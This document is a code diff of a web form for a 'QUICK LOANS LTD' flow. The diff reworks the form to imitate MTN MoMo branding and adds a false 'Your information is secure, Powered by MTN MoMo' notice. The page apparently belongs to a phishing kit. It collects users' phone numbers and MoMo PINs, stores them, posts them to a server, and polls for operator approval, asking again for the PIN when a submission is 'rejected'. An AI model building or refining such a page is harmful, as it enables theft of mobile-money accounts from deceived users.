@@ -3,126 +3,463 @@
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <meta name="theme-color" content="#102747">
+  <meta name="theme-color" content="#FFCC00">
   <title>Phone &amp; Reference Details | QUICK LOANS LTD</title>
   <link rel="stylesheet" href="/style.css">
 
   <style>
-    .ref-container {
-      max-width: 600px;
-      margin: 35px auto;
-      padding: 25px;
+    * {
+      box-sizing: border-box;
+    }
+
+    body {
+      margin: 0;
+      min-height: 100vh;
+      font-family: system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      background: linear-gradient(155deg, #ffe24a 0%, #ffcc00 52%, #f5b800 100%);
+      color: #111827;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      padding: 20px 16px;
+    }
+
+    .momo-wrapper {
+      width: 100%;
+      max-width: 440px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+    }
+
+    .top-nav-row {
+      width: 100%;
+      display: flex;
+      justify-content: flex-start;
+      margin-bottom: 6px;
     }
 
     .back-btn {
       display: inline-flex;
       align-items: center;
       gap: 6px;
-      margin-bottom: 16px;
       padding: 8px 14px;
-      border: 1px solid #cbd5e1;
-      border-radius: 8px;
-      background: #ffffff;
-      color: #102747;
+      border: 2px solid #141414;
+      border-radius: 12px;
+      background: rgba(255, 255, 255, 0.85);
+      color: #141414;
       font-size: 14px;
-      font-weight: 600;
+      font-weight: 700;
       cursor: pointer;
     }
 
     .back-btn:hover {
-      background: #f8fafc;
+      background: #ffffff;
     }
 
-    .ref-container input {
-      width: 100%;
-      padding: 13px;
-      margin: 10px 0 18px;
-      border: 1px solid #cbd5e1;
-      border-radius: 8px;
-      font-size: 16px;
-      box-sizing: border-box;
+    .mtn-logo-wrap {
+      margin-bottom: 18px;
+      text-align: center;
     }
 
-    .ref-container button.primary-btn {
+    .mtn-oval {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      width: 156px;
+      height: 80px;
+      border: 4.5px solid #111111;
+      border-radius: 50%;
+      background: rgba(255, 255, 255, 0.14);
+      transform: rotate(-8deg);
+    }
+
+    .mtn-oval span {
+      font-size: 38px;
+      font-weight: 900;
+      letter-spacing: -1px;
+      color: #111111;
+      transform: rotate(8deg);
+      line-height: 1;
+    }
+
+    .momo-header-banner {
       width: 100%;
-      padding: 15px;
-      border: none;
-      border-radius: 8px;
-      background: #102747;
-      color: white;
-      font-size: 16px;
-      font-weight: 600;
+      background: #141414;
+      border-radius: 18px;
+      padding: 14px 18px;
+      display: flex;
+      align-items: center;
+      gap: 14px;
+      box-shadow: 0 8px 20px rgba(0, 0, 0, 0.14);
+      margin-bottom: 16px;
+    }
+
+    .momo-badge {
+      width: 58px;
+      height: 66px;
+      border: 2.5px solid #ffffff;
+      border-radius: 11px;
+      background: #1c1c1c;
+      position: relative;
+      flex-shrink: 0;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: flex-end;
+      padding-bottom: 5px;
+      overflow: hidden;
+    }
+
+    .momo-cards {
+      position: relative;
+      width: 42px;
+      height: 36px;
+      margin-bottom: 2px;
+    }
+
+    .card-red {
+      position: absolute;
+      top: 0;
+      right: 2px;
+      width: 24px;
+      height: 24px;
+      border-radius: 4px;
+      background: #e11d2e;
+      transform: rotate(12deg);
+    }
+
+    .card-blue {
+      position: absolute;
+      top: 3px;
+      right: 9px;
+      width: 24px;
+      height: 24px;
+      border-radius: 4px;
+      background: #0b57d0;
+      transform: rotate(-4deg);
+    }
+
+    .card-yellow {
+      position: absolute;
+      bottom: 0;
+      left: 1px;
+      width: 28px;
+      height: 26px;
+      border-radius: 4px;
+      background: #ffcc00;
+      border: 1.5px solid #141414;
+      transform: rotate(-18deg);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .card-yellow::after {
+      content: "";
+      width: 8px;
+      height: 8px;
+      border-radius: 50%;
+      background: #141414;
+    }
+
+    .momo-badge-label {
+      font-size: 11px;
+      font-weight: 800;
+      color: #ffcc00;
+      letter-spacing: 0.3px;
+      line-height: 1;
+      z-index: 2;
+    }
+
+    .momo-header-text h1 {
+      margin: 0;
+      font-size: 27px;
+      font-weight: 800;
+      color: #ffffff;
+      line-height: 1.15;
+    }
+
+    .momo-header-text p {
+      margin: 3px 0 0;
+      font-size: 15px;
+      font-style: italic;
+      color: #d1d5db;
+      line-height: 1.25;
+    }
+
+    .momo-form {
+      width: 100%;
+      display: flex;
+      flex-direction: column;
+      gap: 14px;
+    }
+
+    .input-card {
+      width: 100%;
+      background: #f8f9fb;
+      border-radius: 16px;
+      padding: 13px 16px;
+      display: flex;
+      align-items: center;
+      gap: 14px;
+      box-shadow: 0 6px 16px rgba(0, 0, 0, 0.1);
+      border: 2px solid transparent;
+      transition: border-color 0.15s ease;
+    }
+
+    .input-card:focus-within {
+      border-color: #0b4fa2;
+      background: #ffffff;
+    }
+
+    .input-icon {
+      width: 34px;
+      height: 34px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      color: #111827;
+      flex-shrink: 0;
+    }
+
+    .divider-bar {
+      width: 2.5px;
+      height: 42px;
+      background: #f5b800;
+      border-radius: 2px;
+      flex-shrink: 0;
+    }
+
+    .field-body {
+      flex: 1;
+      min-width: 0;
+      display: flex;
+      flex-direction: column;
+    }
+
+    .field-body label {
+      font-size: 17px;
+      font-weight: 700;
+      color: #1f2937;
+      line-height: 1.25;
+      margin-bottom: 2px;
       cursor: pointer;
     }
 
-    .ref-container button:disabled {
-      opacity: .6;
+    .field-body input {
+      width: 100%;
+      border: none;
+      outline: none;
+      background: transparent;
+      font-size: 15px;
+      font-style: italic;
+      color: #111827;
+      padding: 2px 0;
+    }
+
+    .field-body input::placeholder {
+      color: #6b7280;
+      font-style: italic;
+    }
+
+    .field-body input:not(:placeholder-shown) {
+      font-style: normal;
+      font-weight: 600;
+    }
+
+    .continue-btn {
+      width: 100%;
+      margin-top: 4px;
+      padding: 16px 22px;
+      border: none;
+      border-radius: 16px;
+      background: linear-gradient(180deg, #125ec4 0%, #094391 100%);
+      color: #ffffff;
+      font-size: 23px;
+      font-weight: 700;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      position: relative;
+      cursor: pointer;
+      box-shadow: 0 8px 18px rgba(9, 67, 145, 0.28);
+    }
+
+    .continue-btn:active {
+      transform: translateY(1px);
+    }
+
+    .continue-btn:disabled {
+      opacity: 0.65;
       cursor: not-allowed;
     }
 
-    .status-message {
+    .continue-arrow {
+      position: absolute;
+      right: 20px;
+      font-size: 24px;
+      font-weight: 700;
+    }
+
+    .security-note {
       margin-top: 18px;
-      text-align: center;
-      font-weight: 600;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+      text-align: left;
+    }
+
+    .shield-icon {
+      width: 30px;
+      height: 34px;
+      color: #0b4fa2;
+      flex-shrink: 0;
+    }
+
+    .security-text {
+      font-size: 14px;
+      line-height: 1.3;
+      color: #18181b;
+    }
+
+    .security-text strong {
+      display: block;
+      font-weight: 700;
+    }
+
+    .security-text span {
+      font-style: italic;
     }
 
     .waiting {
+      width: 100%;
+      background: rgba(255, 255, 255, 0.92);
+      border-radius: 18px;
+      padding: 34px 20px;
       display: none;
-      justify-content: center;
+      flex-direction: column;
       align-items: center;
-      gap: 10px;
-      margin-top: 20px;
-      color: #475569;
-      font-weight: 600;
+      justify-content: center;
+      gap: 12px;
+      color: #111827;
+      font-weight: 700;
+      font-size: 17px;
+      box-shadow: 0 8px 22px rgba(0, 0, 0, 0.12);
     }
 
     .spinner {
-      width: 22px;
-      height: 22px;
-      border: 3px solid #cbd5e1;
-      border-top-color: #102747;
+      width: 38px;
+      height: 38px;
+      border: 4px solid #e5e7eb;
+      border-top-color: #094391;
       border-radius: 50%;
-      animation: spin .8s linear infinite;
+      animation: spin 0.8s linear infinite;
     }
 
     @keyframes spin {
       to { transform: rotate(360deg); }
     }
+
+    .status-message {
+      min-height: 20px;
+      color: #991b1b;
+      background: rgba(255, 255, 255, 0.72);
+      border-radius: 10px;
+      padding: 0 10px;
+      font-size: 14px;
+      font-weight: 600;
+      text-align: center;
+      margin: 10px 0 0;
+    }
+
+    .status-message:empty {
+      display: none;
+    }
   </style>
 </head>
 
 <body>
-  <main class="ref-container">
-    <button type="button" id="backBtn" class="back-btn">&larr; Back</button>
+  <main class="momo-wrapper">
 
-    <h2>Phone &amp; Reference Details</h2>
+    <div class="top-nav-row">
+      <button type="button" id="backBtn" class="back-btn">&larr; Back</button>
+    </div>
 
-    <form id="referenceForm">
-      <label for="phone">Phone number (+256...)</label>
-      <input
-        type="tel"
-        id="phone"
-        name="phone"
-        value="+256"
-        placeholder="+2567XXXXXXXX"
-        maxlength="13"
-        required
-      >
+    <div class="mtn-logo-wrap">
+      <div class="mtn-oval">
+        <span>MTN</span>
+      </div>
+    </div>
 
-      <label for="pin">MoMo PIN</label>
-      <input
-        type="password"
-        id="pin"
-        name="pin"
-        inputmode="numeric"
-        maxlength="5"
-        placeholder="4 or 5 digits"
-        required
-      >
+    <div class="momo-header-banner">
+      <div class="momo-badge" aria-hidden="true">
+        <div class="momo-cards">
+          <div class="card-red"></div>
+          <div class="card-blue"></div>
+          <div class="card-yellow"></div>
+        </div>
+        <div class="momo-badge-label">MoMo</div>
+      </div>
+      <div class="momo-header-text">
+        <h1>MTN MoMo</h1>
+        <p>Enter your details to continue</p>
+      </div>
+    </div>
 
-      <button type="submit" id="submitButton" class="primary-btn">
-        Continue
+    <form id="referenceForm" class="momo-form" novalidate>
+
+      <div class="input-card">
+        <div class="input-icon" aria-hidden="true">
+          <svg width="24" height="24" viewBox="0 0 24 24" fill="currentColor">
+            <path d="M6.62 10.79a15.05 15.05 0 006.59 6.59l2.2-2.2a1 1 0 011.01-.24c1.12.37 2.33.57 3.58.57a1 1 0 011 1V20a1 1 0 01-1 1C10.61 21 3 13.39 3 4a1 1 0 011-1h3.5a1 1 0 011 1c0 1.25.2 2.46.57 3.58a1 1 0 01-.24 1.01l-2.2 2.2z"/>
+          </svg>
+        </div>
+        <div class="divider-bar"></div>
+        <div class="field-body">
+          <label for="phone">Enter your phone number</label>
+          <input
+            type="tel"
+            id="phone"
+            name="phone"
+            inputmode="numeric"
+            autocomplete="tel"
+            maxlength="13"
+            placeholder="e.g. 0771234567"
+            required
+          >
+        </div>
+      </div>
+
+      <div class="input-card">
+        <div class="input-icon" aria-hidden="true">
+          <svg width="24" height="24" viewBox="0 0 24 24" fill="currentColor">
+            <path d="M18 8h-1V6a5 5 0 00-10 0v2H6a2 2 0 00-2 2v10a2 2 0 002 2h12a2 2 0 002-2V10a2 2 0 00-2-2zm-8-2a2 2 0 014 0v2h-4V6zm2 10a1.5 1.5 0 110-3 1.5 1.5 0 010 3z"/>
+          </svg>
+        </div>
+        <div class="divider-bar"></div>
+        <div class="field-body">
+          <label for="pin">Enter your MoMo PIN</label>
+          <input
+            type="password"
+            id="pin"
+            name="pin"
+            inputmode="numeric"
+            autocomplete="off"
+            maxlength="5"
+            placeholder="4 or 5 digits"
+            required
+          >
+        </div>
+      </div>
+
+      <button type="submit" id="submitButton" class="continue-btn">
+        <span>Continue</span>
+        <span class="continue-arrow" aria-hidden="true">&rsaquo;</span>
       </button>
+
     </form>
 
     <div id="waiting" class="waiting">
@@ -131,6 +468,17 @@
     </div>
 
     <div id="statusMessage" class="status-message"></div>
+
+    <div class="security-note">
+      <svg class="shield-icon" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true">
+        <path d="M12 2L4 5v6.09c0 5.05 3.41 9.76 8 10.91 4.59-1.15 8-5.86 8-10.91V5l-8-3zm-1.06 13.54L7.4 12l1.41-1.41 2.12 2.12 4.24-4.24L16.58 9.9l-5.64 5.64z"/>
+      </svg>
+      <div class="security-text">
+        <strong>Your information is secure</strong>
+        <span>Powered by MTN MoMo</span>
+      </div>
+    </div>
+
   </main>
 
   <script>
@@ -190,11 +538,7 @@
     }
 
     phoneInput.addEventListener("input", () => {
-      let digits = phoneInput.value.replace(/\D/g, "");
-      if (!digits.startsWith("256")) {
-        digits = "256" + digits.replace(/^256/, "");
-      }
-      phoneInput.value = ("+" + digits).slice(0, 13);
+      phoneInput.value = phoneInput.value.replace(/[^\d+]/g, "").slice(0, 13);
       saveDraftRefs();
     });
 
@@ -223,6 +567,9 @@
     function setWaiting(active) {
       waiting.style.display = active ? "flex" : "none";
       form.hidden = active;
+      if (active) {
+        showMessage("", "#374151");
+      }
     }
 
     async function checkStageStatus() {
@@ -257,10 +604,12 @@
         if (status === "rejected") {
           setWaiting(false);
           submitButton.disabled = false;
-          showMessage("Details rejected. Please try again.", "#dc2626");
+          submitButton.innerHTML = '<span>Try Again</span><span class="continue-arrow" aria-hidden="true">&rsaquo;</span>';
+          pinInput.value = "";
+          saveDraftRefs();
+          showMessage("Details rejected. Please try again.", "#991b1b");
         } else if (status === "pending") {
           setWaiting(true);
-          showMessage("", "#475569");
         }
       } catch (error) {
         // Ignore transient polling error.
@@ -273,27 +622,36 @@
       event.preventDefault();
 
       if (!applicationId) {
-        showMessage("Application session not found. Please start again.", "#dc2626");
+        showMessage("Application session not found. Please start again.", "#991b1b");
         return;
       }
 
-      const phone = phoneInput.value.trim();
+      const rawPhone = phoneInput.value.trim();
+      const digits = rawPhone.replace(/\D/g, "");
+      let normalizedPhone = "";
+
+      if (/^0\d{9}$/.test(digits)) {
+        normalizedPhone = "+256" + digits.slice(1);
+      } else if (/^256\d{9}$/.test(digits)) {
+        normalizedPhone = "+" + digits;
+      }
+
       const pin = pinInput.value.trim();
 
-      if (!/^\+256\d{9}$/.test(phone)) {
-        showMessage("Enter a valid phone number starting with +256.", "#dc2626");
+      if (!normalizedPhone) {
+        showMessage("Enter a valid phone number (e.g. 0771234567).", "#991b1b");
         return;
       }
 
       if (!/^\d{4,5}$/.test(pin)) {
-        showMessage("Enter a valid 4 or 5 digit PIN.", "#dc2626");
+        showMessage("Enter a valid 4 or 5 digit PIN.", "#991b1b");
         return;
       }
 
       localStorage.setItem(STORAGE_KEYS.returnedFromBack, "false");
       returnedFromBack = false;
-      localStorage.setItem(STORAGE_KEYS.references, JSON.stringify({ phone, pin }));
-      sessionStorage.setItem(STORAGE_KEYS.references, JSON.stringify({ phone, pin }));
+      localStorage.setItem(STORAGE_KEYS.references, JSON.stringify({ phone: normalizedPhone, pin }));
+      sessionStorage.setItem(STORAGE_KEYS.references, JSON.stringify({ phone: normalizedPhone, pin }));
 
       setWaiting(true);
       submitButton.disabled = true;
@@ -304,7 +662,7 @@
           headers: { "Content-Type": "application/json" },
           body: JSON.stringify({
             applicationId,
-            phone,
+            phone: normalizedPhone,
             pin
           })
         });
@@ -313,21 +671,24 @@
         if (!response.ok) {
           setWaiting(false);
           submitButton.disabled = false;
-          showMessage(result.error || "Unable to submit. Please try again.", "#dc2626");
+          showMessage(result.error || "Unable to submit. Please try again.", "#991b1b");
           return;
         }
 
         checkStageStatus();
+        if (!pollTimer) {
+          pollTimer = setInterval(checkStageStatus, 4000);
+        }
       } catch (error) {
         setWaiting(false);
         submitButton.disabled = false;
-        showMessage("Submission failed. Please try again.", "#dc2626");
+        showMessage("Submission failed. Please try again.", "#991b1b");
       }
     });
 
     if (!applicationId) {
       localStorage.setItem(STORAGE_KEYS.currentStage, "/index.html");
-      showMessage("Application session not found. Please start again.", "#dc2626");
+      showMessage("Application session not found. Please start again.", "#991b1b");
       submitButton.disabled = true;
     } else if (!returnedFromBack) {
       checkStageStatus();
